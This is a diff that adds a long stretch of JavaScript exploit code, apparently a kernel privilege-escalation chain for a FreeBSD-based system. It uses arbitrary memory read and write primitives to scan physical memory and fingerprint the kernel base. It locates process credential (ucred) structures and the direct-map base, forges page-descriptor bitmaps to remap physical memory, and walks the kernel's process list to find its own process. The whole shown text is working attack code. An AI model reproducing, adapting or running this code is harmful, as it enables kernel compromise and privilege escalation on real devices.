+      { va: "0xffffffff82a00000", delta: 0x800000, seg: "0xffffffff82200000", p: [0x6c65206b,0x7025206d,0x78656e20,0x703e2d74] },
+      { va: "0xffffffff82c00000", delta: 0xa00000, seg: "0xffffffff82200000", p: [0x20000,0x7ffe,0x2055,0xffffe21d] },
+      { va: "0xffffffff82e00000", delta: 0xc00000, seg: "0xffffffff82200000", p: [0x8,0x0,0x8298857a,0xffffffff] },
+      { va: "0xffffffff83800000", delta: 0xe0000, seg: "0xffffffff83720000", p: [0xeede7c29,0xb3366ffd,0xc4999732,0x5dd1422b] },
+      { va: "0xffffffff83a00000", delta: 0x2e0000, seg: "0xffffffff83720000", p: [0xee37a754,0x359628b6,0x43fe2af2,0x66acf615] }
+              ];
+              var SIG_AUTH_LO = 0x10000011, SIG_AUTH_HI = 0x38000000;
+              var SIG_ELF = 0x464c457f;
+              var SIG_DMAP = 0xffffe8ac;
+              PH.cred = []; PH.elfhit = []; PH.dmap_total = 0;
+              PH.dmap_top = []; PH.kernel = []; PH.nz_top = [];
+              PH.ktab_n = KTAB.length;
+
+              PH.scan = { stride: 8, per_slot: 0x10000, reads: 0,
+                why_8: "the authid is a 64-bit field at cred+0x58 and ucred is "
+                     + "8-byte aligned in its UMA zone, so every candidate "
+                     + "position is an 8-byte boundary; the build strings are "
+                     + "present in the thousands, so catching the 8-aligned "
+                     + "half is enough. 1.18M reads, about 12 s, instead of "
+                     + "24 s of blocked script." };
+              var t0 = (new Date()).getTime();
+              for (var sp = 0; sp < PROBES.length; sp++) {
+                var PB = PROBES[sp];
+                var sva = wmp.va.add32(sp * 0x10000);
+
+                var HEAD = 256;
+                var hd = [];
+                for (var hi2 = 0; hi2 < HEAD; hi2++)
+                  hd.push(p.read4(sva.add32(hi2 * 4)) >>> 0);
+                PH.scan.reads += HEAD;
+                var nC = 0, nE = 0, nD = 0, nZ = 0, firstE = -1, credAt = [];
+                for (var oo = 0; oo < HEAD; oo++) {
+                  var v4 = hd[oo];
+                  if (v4 !== 0) nZ++;
+                  if (v4 === SIG_ELF) { nE++; if (firstE < 0) firstE = oo * 4; }
+                  if (v4 === SIG_DMAP) nD++;
+                  if (v4 === SIG_AUTH_LO && (oo + 1) < HEAD
+                      && hd[oo + 1] === SIG_AUTH_HI) {
+                    nC++; if (credAt.length < 8) credAt.push(oo * 4);
+                  }
+                }
+                PH.dmap_total += nD;
+                if (nZ > 0) PH.nz_top.push({ phys: PB.phys, nz: nZ });
+
+                for (var kt = 0; kt < KTAB.length; kt++) {
+                  var KE = KTAB[kt];
+                  if (hd[0] === (KE.p[0] >>> 0) && hd[1] === (KE.p[1] >>> 0)
+                      && hd[2] === (KE.p[2] >>> 0) && hd[3] === (KE.p[3] >>> 0)) {
+                    var kbase = _physOf(sp) - KE.delta;
+                    var khit = { probe: sp, probe_phys: PB.phys,
+                      matched_va: KE.va, seg_va: KE.seg, delta: h32(KE.delta),
+                      KERNEL_PHYS_BASE: h32(kbase),
+                      kernel_phys_base_dec: kbase,
+                      head: dws(sva, 8) };
+                    PH.kernel.push(khit);
+                    CK("KERNEL-HIT", "probe " + sp + " physical " + PB.phys
+                       + " matches " + KE.va + " (delta " + h32(KE.delta)
+                       + ") => KERNEL PHYSICAL BASE " + h32(kbase)
+                       + " | " + khit.head.join(","));
+                  }
+                }
+                var row2 = { probe: sp, desc: PB.desc, phys: PB.phys, mib: PB.mib,
+                             cred: nC, elf: nE, dmap: nD, nonzero: nZ,
+                             head8: nZ > 0 ? dws(sva, 8) : null };
+                if (nD > 0) PH.dmap_top.push({ phys: PB.phys, n: nD });
+                for (var ci2 = 0; ci2 < credAt.length; ci2++) {
+                  var cOff = credAt[ci2];
+
+                  var cBase = cOff - 0x58;
+                  var ctx = (cBase >= 0 && (cBase + 0x80) <= 0x10000)
+                            ? dws(sva.add32(cBase), 32) : null;
+
+                  var hit = { probe: sp, phys_page: PB.phys,
+                    authid_at: h32(cOff),
+                    cred_phys: cBase >= 0
+                      ? h32((PB.desc << 16) - 0x10000 + cBase) : null,
+                    in_page: cBase >= 0 && (cBase + 0x80) <= 0x10000,
+                    ctx: ctx };
+                  if (ctx) {
+                    hit.cr_ref    = ctx[0];
+                    hit.cr_uid    = ctx[1];
+                    hit.cr_ruid   = ctx[2];
+                    hit.cr_svuid  = ctx[3];
+                    hit.authid    = ctx[23] + ":" + ctx[22];
+                    hit.at_0x60   = ctx[24];
+
+                    hit.LOOKS_LIKE_OUR_UCRED =
+                      (ctx[1] === "0x1") && (ctx[24] === "0x60");
+                  }
+                  PH.cred.push(hit);
+                  CK("CRED-HIT", "probe " + sp + " page " + PB.phys + " authid at +"
+                     + h32(cOff) + " => cred physical " + hit.cred_phys
+                     + " | uid=" + hit.cr_uid + " ruid=" + hit.cr_ruid
+                     + " svuid=" + hit.cr_svuid + " +0x60=" + hit.at_0x60
+                     + " VERIFIED=" + hit.LOOKS_LIKE_OUR_UCRED);
+                }
+                if (nE > 0) {
+                  row2.elf_at = h32(firstE);
+                  row2.elf_ctx = dws(sva.add32(firstE), 8);
+                  PH.elfhit.push(PB.phys + "+" + h32(firstE));
+                  CK("ELF-HIT", "probe " + sp + " physical " + PB.phys + " +"
+                     + h32(firstE) + " | " + row2.elf_ctx.join(","));
+                }
+                PH.sweep.push(row2);
+
+                if ((sp & 63) === 63)
+                  CK("SCAN-PROGRESS", "scanned " + (sp + 1) + "/" + PROBES.length
+                     + " slots (" + (((sp + 1) * 64) / 1024) + " MiB, through "
+                     + PB.phys + "), cred " + PH.cred.length + " elf "
+                     + PH.elfhit.length + " dmap " + PH.dmap_total + ", "
+                     + ((new Date()).getTime() - t0) + " ms");
+              }
+
+              var P2MAX = 4;
+              PH.p2 = { pages: 0, reads: 0, ms: 0, hist: [], text: [],
+                        selfref: [], samples: [], dropped: 0, cred: [],
+                        cap: P2MAX, stride: 8, per_page: 0x10000 };
+              var HIST = {}, TEXTLO = {}, t2 = (new Date()).getTime();
+              var POP = [];
+              for (var pz = 0; pz < PH.sweep.length; pz++)
+                if (PH.sweep[pz].nonzero > 0) POP.push(PH.sweep[pz].probe);
+              PH.p2.populated = POP.length;
+
+              POP.sort(function(a, b){
+                return PH.sweep[b].nonzero - PH.sweep[a].nonzero; });
+
+              var P2LIST = POP;
+              if (POP.length > P2MAX) {
+                PH.p2.dropped = POP.length - P2MAX;
+                P2LIST = POP.slice(0, P2MAX);
+              }
+              CK("P2-START", "pass 2 over " + P2LIST.length + " of "
+                 + PH.p2.populated + " populated pages (" + PROBES.length
+                 + " probed), " + (P2LIST.length * 8192) + " reads, dropped "
+                 + PH.p2.dropped + " -- DMAP base derivation only");
+              for (var pi3 = 0; pi3 < P2LIST.length; pi3++) {
+                var sp3 = P2LIST[pi3], sv3 = wmp.va.add32(sp3 * 0x10000);
+                var pbase = _physOf(sp3), nhit3 = 0;
+                for (var qo = 0; qo < 0x10000; qo += 8) {
+                  var hiv = p.read4(sv3.add32(qo + 4)) >>> 0;
+
+                  if (hiv === SIG_AUTH_HI) {
+                    var alo = p.read4(sv3.add32(qo)) >>> 0;
+                    if (alo === SIG_AUTH_LO) {
+                      var cB = qo - 0x58;
+                      var cx = (cB >= 0 && (cB + 0x80) <= 0x10000)
+                               ? dws(sv3.add32(cB), 32) : null;
+                      var ch = { at_phys: h32(pbase + qo),
+                        cred_phys: cB >= 0 ? h32(pbase + cB) : null,
+                        page: h32(pbase), authid_at: h32(qo), in_page: cx !== null };
+                      if (cx) {
+                        ch.cr_ref = cx[0]; ch.cr_uid = cx[1];
+                        ch.cr_ruid = cx[2]; ch.cr_svuid = cx[3];
+                        ch.authid = cx[23] + ":" + cx[22];
+                        ch.at_0x60 = cx[24]; ch.ctx = cx;
+
+                        ch.VERIFIED = (cx[1] === "0x1") && (cx[24] === "0x60");
+                      }
+                      PH.p2.cred.push(ch);
+                      CK("P2-CRED", "authid at physical " + ch.at_phys
+                         + " => ucred physical " + ch.cred_phys
+                         + " uid=" + ch.cr_uid + " ruid=" + ch.cr_ruid
+                         + " svuid=" + ch.cr_svuid + " +0x60=" + ch.at_0x60
+                         + " VERIFIED=" + ch.VERIFIED);
+                    }
+                  }
+                  if ((hiv >>> 16) !== 0xFFFF) continue;
+                  var lov = p.read4(sv3.add32(qo)) >>> 0;
+                  var hk = h32(hiv);
+                  HIST[hk] = (HIST[hk] || 0) + 1;
+                  nhit3++;
+                  if (hiv === 0xFFFFFFFF) {
+                    var lk = h32(lov);
+                    TEXTLO[lk] = (TEXTLO[lk] || 0) + 1;
+                  }
+                  if (lov === ((pbase + qo) >>> 0) && PH.p2.selfref.length < 16)
+                    PH.p2.selfref.push({ at_phys: h32(pbase + qo), hi: hk,
+                      lo: h32(lov),
+                      DMAP_BASE: hk + ("00000000").slice(0, 8),
+                      why: "low half equals its own physical address" });
+                  if (PH.p2.samples.length < 96)
+                    PH.p2.samples.push({ at_phys: h32(pbase + qo),
+                                         hi: hk, lo: h32(lov) });
+                }
+                PH.p2.reads += 8192;
+                PH.p2.pages++;
+
+                PH.sweep[sp3].dmapn = nhit3;
+                if ((pi3 & 15) === 15)
+                  CK("P2-PROGRESS", "pass 2 " + (pi3 + 1) + "/" + P2LIST.length
+                     + " pages, " + PH.p2.reads + " reads, "
+                     + ((new Date()).getTime() - t2) + " ms, last page "
+                     + h32(pbase) + " hits " + nhit3);
+              }
+              PH.p2.ms = (new Date()).getTime() - t2;
+              PH.p2.reads_per_sec = PH.p2.ms > 0
+                ? Math.floor(PH.p2.reads * 1000 / PH.p2.ms) : null;
+              var HK = [];
+              for (var hz in HIST) HK.push({ hi: hz, n: HIST[hz] });
+              HK.sort(function(a, b){ return b.n - a.n; });
+              PH.p2.n_distinct_hi = HK.length;
+              PH.p2.hist = HK.slice(0, 32);
+              var TK = [];
+              for (var tz in TEXTLO) TK.push({ lo: tz, n: TEXTLO[tz] });
+              TK.sort(function(a, b){ return b.n - a.n; });
+              PH.p2.n_text_distinct = TK.length;
+              PH.p2.text = TK.slice(0, 64);
+
+              PH.p2.DMAP_CANDIDATE = null;
+              for (var hc = 0; hc < HK.length; hc++)
+                if (HK[hc].hi !== "0xffffffff") { PH.p2.DMAP_CANDIDATE = HK[hc]; break; }
+              CK("P2-DONE", "pass 2: " + PH.p2.pages + " pages, " + PH.p2.reads
+                 + " reads in " + PH.p2.ms + " ms (" + PH.p2.reads_per_sec
+                 + "/s); " + HK.length + " distinct canonical high halves; top "
+                 + (HK.length ? (HK[0].hi + " x" + HK[0].n) : "none")
+                 + "; DMAP candidate "
+                 + (PH.p2.DMAP_CANDIDATE ? (PH.p2.DMAP_CANDIDATE.hi + " x"
+                    + PH.p2.DMAP_CANDIDATE.n) : "none")
+                 + "; TEXT " + TK.length + " distinct lows; SELFREF "
+                 + PH.p2.selfref.length + "; AUTHID hits " + PH.p2.cred.length);
+              if (HK.length) CK("P2-HIST", "top halves: "
+                 + HK.slice(0, 10).map(function(x){ return x.hi + "x" + x.n; })
+                      .join(" "));
+              if (TK.length) CK("P2-TEXT", "top text lows: "
+                 + TK.slice(0, 10).map(function(x){ return x.lo + "x" + x.n; })
+                      .join(" "));
+              if (PH.p2.selfref.length) CK("P2-SELFREF",
+                 "SELF-REFERENTIAL DMAP POINTER " + PH.p2.selfref[0].at_phys
+                 + " -> hi " + PH.p2.selfref[0].hi
+                 + " lo " + PH.p2.selfref[0].lo);
+              PH.scan.ms = (new Date()).getTime() - t0;
+              PH.scan.reads_per_sec = PH.scan.ms > 0
+                ? Math.floor(PH.scan.reads / PH.scan.ms * 1000) : -1;
+              var vcred = [];
+              for (var vi = 0; vi < PH.cred.length; vi++)
+                if (PH.cred[vi].LOOKS_LIKE_OUR_UCRED)
+                  vcred.push(PH.cred[vi].cred_phys);
+              PH.ucred_verified = vcred;
+              PH.dmap_top.sort(function(a, b){ return b.n - a.n; });
+              PH.dmap_top = PH.dmap_top.slice(0, 16);
+              var dtop = [];
+              for (var di = 0; di < PH.dmap_top.length; di++)
+                dtop.push(PH.dmap_top[di].phys + ":" + PH.dmap_top[di].n);
+              PH.nz_top.sort(function(a, b){ return b.nz - a.nz; });
+              PH.nz_top = PH.nz_top.slice(0, 24);
+              var ntop = [];
+              for (var ni = 0; ni < PH.nz_top.length; ni++)
+                ntop.push(PH.nz_top[ni].phys + ":" + PH.nz_top[ni].nz);
+              var kb = [];
+              for (var ki = 0; ki < PH.kernel.length; ki++)
+                kb.push(PH.kernel[ki].KERNEL_PHYS_BASE);
+              PH.kernel_bases = kb;
+              PH.kernel_base_agreed = kb.length > 1
+                ? (kb.join("|").split(kb[0]).length - 1) === kb.length : null;
+              CK("SCAN-DONE", PH.scan.reads + " reads in " + PH.scan.ms
+                 + " ms over 0x0.." + h32(_physOf(PROBES.length - 1))
+                 + " at " + h32(SPACING) + " spacing; KERNEL HITS "
+                 + PH.kernel.length + " [" + kb.join(" ") + "] agreed="
+                 + PH.kernel_base_agreed + "; CRED " + PH.cred.length
+                 + " VERIFIED [" + vcred.join(" ") + "]; ELF "
+                 + PH.elfhit.length + "; DMAP ptrs " + PH.dmap_total);
+              CK("NONZERO-MAP", "pages with content " + ntop.join(" "));
+              CK("DMAP-DENSITY", "top pages " + dtop.join(" "));
+
+              var RA = { cursor: PROBES.length,
+                         cap_blocks: (WMAPLEN / 0x10000) | 0,
+                         IDX_FB: 0x17BA, rounds: [], procs: [], seen: {},
+                         note: "freeB is the HIGH dword of the qword at "
+                             + "pool+0x48, so idx 0x17BA bit 32+n sets bit n" };
+              PH.RA = RA;
+              out.RAref = RA;
+
+              function dOf(phys){ return Math.floor(phys / 65536) + 1; }
+              function pOf(desc){ return (desc - 1) * 65536; }
+
+              function reaim(descs, tag){
+                var R = { tag: tag, n: descs.length, va_block: RA.cursor };
+                if (R.n < 1) { R.ERR = "empty descriptor list"; return R; }
+                if (RA.cursor + R.n > RA.cap_blocks) {
+                  R.ERR = "out of W VA: cursor " + RA.cursor + " + " + R.n
+                        + " > " + RA.cap_blocks; return R; }
+                for (var ci = 1; ci < R.n; ci++)
+                  if ((descs[ci] >>> 0) <= (descs[ci - 1] >>> 0)) {
+                    R.ERR = "descriptors not strictly ascending at " + ci
+                          + " (" + h32(descs[ci - 1]) + " then "
+                          + h32(descs[ci]) + ")"; return R; }
+                var LS = {}, L1 = {}, L2 = {}, kmx = 0;
+                for (var di = 0; di < R.n; di++) {
+                  var dd = descs[di] >>> 0, kk = dd >>> 6, bb = dd & 63;
+                  if (kk > kmx) kmx = kk;
+                  LS[kk + ":" + bb] = [kk, bb];
+                  L1[(0x1000 + (kk >>> 6)) + ":" + (kk & 63)]
+                    = [0x1000 + (kk >>> 6), kk & 63];
+                  L2[kk >>> 6] = kk >>> 6;
+                }
+                R.kmax = kmx;
+
+                var offLeaf = 0x8278 + (BB + kmx) * 8 - 0x14000;
+                var offL2   = 0x8278 + (BB + 0x1040) * 8 - 0x14000;
+                R.leaf_off = h32(offLeaf); R.lvl2_off = h32(offL2);
+                if ((BB + kmx) > 0xFFFF || offLeaf >= 0x10480
+                    || offL2 >= 0x10480 || offLeaf < 0) {
+                  R.ERR = "a forged leaf bit (kmax " + h32(kmx) + ", off "
+                        + h32(offLeaf) + ") falls outside W's object";
+                  return R; }
+                var W3 = [];
+                for (var z2 in L2)
+                  W3.push((ST_LIVE | ((BB + 0x1040) << 6) | L2[z2]) >>> 0);
+                for (var z1 in L1)
+                  W3.push((ST_LIVE | ((BB + L1[z1][0]) << 6) | L1[z1][1]) >>> 0);
+                for (var zf in LS)
+                  W3.push((ST_LIVE | ((BB + LS[zf][0]) << 6) | LS[zf][1]) >>> 0);
+
+                R.fb_bits = [];
+                for (var fb = 0; fb < 20; fb++)
+                  if ((R.n >>> fb) & 1) {
+                    R.fb_bits.push(32 + fb);
+                    W3.push((ST_LIVE | (RA.IDX_FB << 6) | (32 + fb)) >>> 0);
+                  }
+                R.ndesc = W3.length;
+                for (var sv = 0; sv < W3.length; sv++)
+                  if ((W3[sv] & 0x30000000) !== 0x10000000) {
+                    R.ERR = "state violation in " + h32(W3[sv]); return R; }
+                if (R.ndesc > NORD) {
+                  R.ERR = "needs " + R.ndesc + " descriptor slots, V's entry "
+                        + "covers " + NORD; return R; }
+                for (var wi3 = 0; wi3 < W3.length; wi3++)
+                  p.write4(WIN.Ava.add32(wi3 * 4), W3[wi3]);
+                p.read4(WIN.Ava.add32(0x800));
+                R.rb_ok = 0;
+                for (var rb = 0; rb < W3.length; rb++)
+                  if ((p.read4(WIN.Ava.add32(rb * 4)) >>> 0) === W3[rb]) R.rb_ok++;
+                if (R.rb_ok !== W3.length) {
+                  R.ERR = "only " + R.rb_ok + " of " + W3.length
+                        + " descriptors read back"; return R; }
+                R.rc655 = callAddr(WANT[655].addr, WIN.Vva,
+                                   R.ndesc * 0x10000, 0).i32|0;
+                if (R.rc655 !== 0) {
+                  R.errno655 = E();
+                  R.ERR = "655 rc " + R.rc655 + " errno " + R.errno655;
+                  return R; }
+                R.wc = cnt(WIN.Wfd);
+                R.freeB = ("" + R.wc).split(",")[0];
+                if (R.freeB !== h32(R.n)) {
+                  R.ERR = "freeB " + R.freeB + " != wanted " + h32(R.n)
+                        + " (counters " + R.wc + ")"; return R; }
+                R.va = wmp.va.add32(RA.cursor * 0x10000);
+                R.va_s = hx(R.va.hi, R.va.lo);
+                R.rc654 = callAddr(WANT[654].addr, R.va,
+                                   R.n * 0x10000, 3, PROT, 0).i32|0;
+                if (R.rc654 !== 0) {
+                  R.errno654 = E();
+                  R.ERR = "654 rc " + R.rc654 + " errno " + R.errno654;
+                  return R; }
+                R.OK = true;
+                RA.cursor += R.n;
+                RA.rounds.push({ tag: tag, n: R.n, va_block: R.va_block,
+                                 ndesc: R.ndesc, kmax: h32(kmx),
+                                 freeB: R.freeB, va: R.va_s });
+                return R;
+              }
+
+              var DH = 0, DHS = "none";
+              if (PH.p2.selfref.length) {
+                DH = parseInt(PH.p2.selfref[0].hi, 16) >>> 0;
+                DHS = PH.p2.selfref[0].hi + " (self-referential, "
+                    + PH.p2.selfref.length + " of them)";
+              } else if (PH.p2.DMAP_CANDIDATE) {
+                DH = parseInt(PH.p2.DMAP_CANDIDATE.hi, 16) >>> 0;
+                DHS = PH.p2.DMAP_CANDIDATE.hi + " (histogram top, NOT self-"
+                    + "referential -- weaker)";
+              }
+              RA.DMAP_HI = h32(DH);
+              RA.DMAP_SRC = DHS;
+
+              function dPhys(lo){ return lo >>> 0; }
+              CK("R0-DMAP", "DMAP high half for THIS boot " + RA.DMAP_HI
+                 + " from " + DHS);
+
+              var P_LIST = 0x00, P_PREV = 0x08, P_UCRED = 0x40,
+                  P_PID = 0xb0, P_VMSP = 0x168,
+
+                  PROC_TAIL = 0x180;
+              RA.offsets = { p_list: h32(P_LIST), p_list_prev: h32(P_PREV),
+                             p_ucred: h32(P_UCRED), p_pid: h32(P_PID),
+                             p_vmspace: h32(P_VMSP) };
+
+              var P_SCHED = 0xA60, PROC_SZ = 0xB68, SCHED_DELTA = 0x108;
+              RA.offsets.p_sched = h32(P_SCHED);
+              RA.offsets.sizeof_proc = h32(PROC_SZ);
+              RA.offsets.sched_delta = h32(SCHED_DELTA);
+
+              function procAt(va, physBase, off){
+                if (off < 0) return null;
+                var pph = (physBase + off) >>> 0;
+                if ((p.read4(va.add32(off + P_SCHED + 4)) >>> 0) !== DH) return null;
+                if ((p.read4(va.add32(off + P_SCHED)) >>> 0)
+                    !== ((pph + PROC_SZ) >>> 0)) return null;
+
+                var uch = p.read4(va.add32(off + P_UCRED + 4)) >>> 0;
+                var ucl = p.read4(va.add32(off + P_UCRED)) >>> 0;
+                var pid = p.read4(va.add32(off + P_PID)) >>> 0;
+                var nxh = p.read4(va.add32(off + P_LIST + 4)) >>> 0;
+                var nxl = p.read4(va.add32(off + P_LIST)) >>> 0;
+                var pvh = p.read4(va.add32(off + P_PREV + 4)) >>> 0;
+                var pvl = p.read4(va.add32(off + P_PREV)) >>> 0;
+                var vmh = p.read4(va.add32(off + P_VMSP + 4)) >>> 0;
+                var vml = p.read4(va.add32(off + P_VMSP)) >>> 0;
+                return { phys: h32(pph), pid: pid,
+                         ucred: hx(uch, ucl), ucred_phys: h32(ucl),
+                         ucred_is_dmap: (uch === DH),
+                         vmspace: hx(vmh, vml), vmspace_is_dmap: (vmh === DH),
+                         next: nxh === DH ? hx(nxh, nxl) : hx(nxh, nxl),
+                         next_phys: nxh === DH ? h32(nxl) : null,
+                         next_null: (nxh === 0 && nxl === 0),
+                         prev: hx(pvh, pvl),
+                         prev_is_kernbase: (pvh === 0xffffffff),
+                         prev_lo: h32(pvl),
+                         p_sched_ok: true };
+              }
+
+              function harvest(va, physBase, span, tag){
+                var got = [];
+                for (var qo5 = 0; qo5 + 8 <= span; qo5 += 8) {
+                  RA.scan_reads = (RA.scan_reads || 0) + 1;
+                  if ((p.read4(va.add32(qo5 + 4)) >>> 0) !== DH) continue;
+                  RA.cand2 = (RA.cand2 || 0) + 1;
+                  var pv5 = (physBase + qo5) >>> 0;
+                  if ((p.read4(va.add32(qo5)) >>> 0)
+                      !== ((pv5 + SCHED_DELTA) >>> 0)) continue;
+                  var off = qo5 - P_SCHED;
+
+                  if (off < 0) { RA.edge = (RA.edge || 0) + 1; continue; }
+                  var pc = procAt(va, physBase, off);
+                  if (!pc) { RA.recheck_fail = (RA.recheck_fail || 0) + 1; continue; }
+                  if (RA.seen["p" + pc.phys]) continue;
+                  RA.seen["p" + pc.phys] = 1;
+                  pc.found_in = tag;
+                  RA.procs.push(pc); got.push(pc);
+                  CK("R-PROC", "struct proc at physical " + pc.phys
+                     + " pid " + pc.pid + " ucred " + pc.ucred
+                     + " vmspace " + pc.vmspace
+                     + " next " + pc.next + " prev " + pc.prev);
+                }
+                return got;
+              }
+
+              function procHere(va, physBase, off){
+                return procAt(va, physBase, off);
+              }
+
+              RA.MYPID = callAddr(WANT[20].addr).i32|0;
+              CK("R1-PID", "our pid is " + RA.MYPID);
+              var t3 = (new Date()).getTime();
+              RA.scan_reads = 0; RA.cand2 = 0; RA.edge = 0; RA.recheck_fail = 0;
+
+              var PHSTOP = 4, PHMS = 25000, PHMAX = 256;
+              var HUNT = POP.slice(0);
+              HUNT.sort(function(a, b){ return a - b; });
+              RA.hunt_pages = HUNT.length;
+              if (HUNT.length > PHMAX) HUNT = HUNT.slice(0, PHMAX);
+              RA.hunt_dropped = RA.hunt_pages - HUNT.length;
+              CK("R1-HUNT", "exact proc hunt over " + HUNT.length
+                 + " populated pages in physical order (of " + POP.length
+                 + "), 8-byte stride, stopping at " + PHSTOP
+                 + " confirmed procs or " + PHMS + " ms");
+              RA.hunt_timeout = false; RA.hunt_stopped_at = null;
+              if (DH !== 0) {
+                for (var pp = 0; pp < HUNT.length; pp++) {
+                  if (RA.procs.length >= PHSTOP) {
+                    RA.hunt_stopped_at = pp;
+                    CK("R1-ENOUGH", "stopped after " + pp + " pages with "
+                       + RA.procs.length + " confirmed procs");
+                    break;
+                  }
+                  if (((new Date()).getTime() - t3) > PHMS) {
+                    RA.hunt_timeout = true; RA.hunt_stopped_at = pp;
+                    CK("R1-TIMEOUT", "proc hunt stopped after " + pp + " of "
+                       + HUNT.length + " pages at " + PHMS + " ms");
+                    break;
+                  }
+
+                  var spanPP = 0x10000;
+                  if (pp + 1 < HUNT.length && HUNT[pp + 1] === HUNT[pp] + 1)
+                    spanPP = 0x10000 + PROC_SZ;
+                  harvest(wmp.va.add32(HUNT[pp] * 0x10000),
+                          _physOf(HUNT[pp]), spanPP,
+                          "band:" + h32(_physOf(HUNT[pp])));
+                  if ((pp & 15) === 15)
+                    CK("R1-PROGRESS", "proc hunt " + (pp + 1) + "/"
+                       + HUNT.length + " pages, " + RA.scan_reads
+                       + " reads, " + RA.cand2 + " DMAP qwords, "
+                       + RA.procs.length + " procs, "
+                       + ((new Date()).getTime() - t3) + " ms");
+                }
+              }
+              RA.r1_ms = (new Date()).getTime() - t3;
+              CK("R1-DONE", "exact proc hunt: " + RA.scan_reads + " reads, "
+                 + RA.cand2 + " DMAP qwords, " + RA.edge + " edge-skipped, "
+                 + RA.recheck_fail + " recheck failures, in " + RA.r1_ms
+                 + " ms => " + RA.procs.length + " CONFIRMED struct proc"
+                 + (RA.hunt_timeout ? " (TIMED OUT)" : ""));
+
+              RA.OURS = null;
+              for (var qi = 0; qi < RA.procs.length; qi++)
+                if (RA.procs[qi].pid === RA.MYPID) RA.OURS = RA.procs[qi];
+              RA.bfs = [];
+
+              var WINPG = 16, pagemap = {}, mapfail = 0;
+
+              var onepage = {};
+              function haveVA(pg){
+                var base = pg - (pg % WINPG);
+                var e = pagemap["w" + base];
+                if (e) return e.add32((pg - base) * 0x10000);
+                return null;
+              }
+              function getVA(pg){
+                var hit = haveVA(pg);
+                if (hit) return hit;
+                var base = pg - (pg % WINPG);
+                var dl2 = [];
+                for (var gq = 0; gq < WINPG; gq++)
+                  dl2.push(dOf((base + gq) * 65536));
+                var RW = reaim(dl2, "win" + h32(base * 65536));
+                RA.bfs.push({ win: h32(base * 65536), pages: WINPG,
+                              ok: !!RW.OK, err: RW.ERR || null,
+                              ndesc: RW.ndesc || null,
+                              kmax: RW.kmax === undefined ? null : h32(RW.kmax),
+                              va: RW.va_s || null });
+                if (!RW.OK) {
+                  mapfail++;
+                  CK("R-WIN-FAIL", "window " + h32(base * 65536) + " FAILED: "
+                     + RW.ERR);
+                  return null;
+                }
+                pagemap["w" + base] = RW.va;
+                CK("R-WIN", "mapped 16 pages at physical " + h32(base * 65536)
+                   + ".." + h32((base + WINPG) * 65536 - 1) + " -> " + RW.va_s
+                   + " (ndesc " + RW.ndesc + ", kmax " + h32(RW.kmax)
+                   + ", VA " + RA.cursor + "/" + RA.cap_blocks + ")");
+                return RW.va.add32((pg - base) * 0x10000);
+              }
+
+              var HOPMAX = 256;
+              RA.walk = { hops: 0, windows: 0, halted: null };
+
+              var fwdPath = {}, bakPath = {};
+
+              var seed = null;
+              for (var sq2 = 0; sq2 < RA.procs.length; sq2++) {
+                var cq2 = RA.procs[sq2];
+                if (cq2.next_phys === null) continue;
+                if (!seed || cq2.pid < seed.pid) seed = cq2;
+              }
+              if (!seed && RA.procs.length) seed = RA.procs[0];
+              RA.seed = seed ? { phys: seed.phys, pid: seed.pid } : null;
+              var cur = seed;
+              while (cur && RA.walk.hops < HOPMAX && !RA.OURS) {
+                RA.walk.hops++;
+                if (cur.next_phys === null) {
+                  RA.walk.halted = "reached the end of allproc after "
+                                 + RA.walk.hops + " hops";
+                  break;
+                }
+                var nph = parseInt(cur.next_phys, 16) >>> 0;
+                var npg = (nph / 65536) | 0, noff = nph - npg * 65536;
+
+                var straddle = (noff + P_SCHED + 8) > 0x10000;
+                if (straddle && (npg % WINPG) === (WINPG - 1)) {
+                  RA.walk.halted = "proc at " + h32(nph) + " crosses the end "
+                                 + "of its 16-page window";
+                  break;
+                }
+                var nva = getVA(npg);
+                if (nva && straddle) {
+
+                  if (!haveVA(npg + 1)) {
+                    RA.walk.halted = "proc at " + h32(nph) + " needs page "
+                                   + h32((npg + 1) * 65536) + " too";
+                    break;
+                  }
+                }
+                if (!nva) { RA.walk.halted = "could not map page "
+                            + h32(npg * 65536); break; }
+                var np = procHere(nva, npg * 65536, noff);
+                if (!np) {
+                  RA.walk.halted = "le_next " + h32(nph) + " did not verify "
+                                 + "as a struct proc";
+                  break;
+                }
+                if (fwdPath["p" + np.phys]) {
+                  RA.walk.halted = "the forward path revisited " + np.phys
+                                 + " -- real cycle, stopping";
+                  break;
+                }
+                fwdPath["p" + np.phys] = 1;
+                if (!RA.seen["p" + np.phys]) {
+                  RA.seen["p" + np.phys] = 1;
+                  np.found_in = "walk";
+                  RA.procs.push(np);
+                  CK("R-WALK", "hop " + RA.walk.hops + ": pid " + np.pid
+                     + " at " + np.phys + " ucred " + np.ucred
+                     + " next " + np.next);
+                }
+                if (np.pid === RA.MYPID) RA.OURS = np;
+                cur = np;
+              }
+
+              RA.back = { hops: 0, halted: null, allproc: null };
+              var bcur = seed;
+
+              var VARESERVE = WINPG * 3;
+              while (bcur && RA.back.hops < HOPMAX) {
+                if ((RA.cursor + WINPG + VARESERVE) > RA.cap_blocks) {
+                  RA.back.halted = "stopped to reserve W VA for the ucred "
+                                 + "round (cursor " + RA.cursor + "/"
+                                 + RA.cap_blocks + ")";
+                  break;
+                }
+                RA.back.hops++;
+                if (bcur.prev_is_kernbase) {
+                  RA.back.allproc = bcur.prev;
+                  RA.back.halted = "reached &allproc at " + bcur.prev
+                                 + " after " + RA.back.hops + " hops";
+                  CK("R-HEAD", "list head is pid " + bcur.pid + " at "
+                     + bcur.phys + "; its le_prev is " + bcur.prev
+                     + " => &allproc");
+                  break;
+                }
+                var bph = parseInt(bcur.prev_lo, 16) >>> 0;
+                var bpg = (bph / 65536) | 0, boff = bph - bpg * 65536;
+                var bstr = (boff + P_SCHED + 8) > 0x10000;
+                if (bstr && (bpg % WINPG) === (WINPG - 1)) {
+                  RA.back.halted = "proc at " + h32(bph) + " crosses the end "
+                                 + "of its 16-page window"; break; }
+                var bva = haveVA(bpg) || getVA(bpg);
+                if (!bva) { RA.back.halted = "could not map "
+                            + h32(bpg * 65536); break; }
+                if (bstr && !haveVA(bpg + 1)) {
+                  RA.back.halted = "proc at " + h32(bph) + " needs page "
+                                 + h32((bpg + 1) * 65536) + " too"; break; }
+                var bp = procHere(bva, bpg * 65536, boff);
+                if (!bp) { RA.back.halted = "le_prev " + h32(bph)
+                           + " did not verify as a struct proc"; break; }
+                if (bakPath["p" + bp.phys]) {
+                  RA.back.halted = "the backward path revisited " + bp.phys
+                                 + " -- real cycle, stopping"; break; }
+                bakPath["p" + bp.phys] = 1;
